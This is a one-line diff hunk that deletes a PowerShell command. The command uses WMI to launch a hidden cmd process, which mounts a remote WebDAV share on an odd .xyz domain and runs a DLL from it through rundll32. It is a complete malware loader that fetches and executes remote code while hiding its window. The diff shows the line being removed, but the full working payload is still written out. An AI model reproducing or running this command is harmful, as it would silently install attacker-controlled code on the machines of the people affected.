@@ -1,1 +1,0 @@
-$si=([wmiclass]'Win32_ProcessStartup').CreateInstance();$si.ShowWindow=0;([wmiclass]'Win32_Process').Create('cmd /c pushd \\nbcv.fagaheestedlali.xyz@SSL\9e33fdbc-bf42-415e-9fab-b56284facbc2 & rundll32 we.ch,#1',$null,$si)
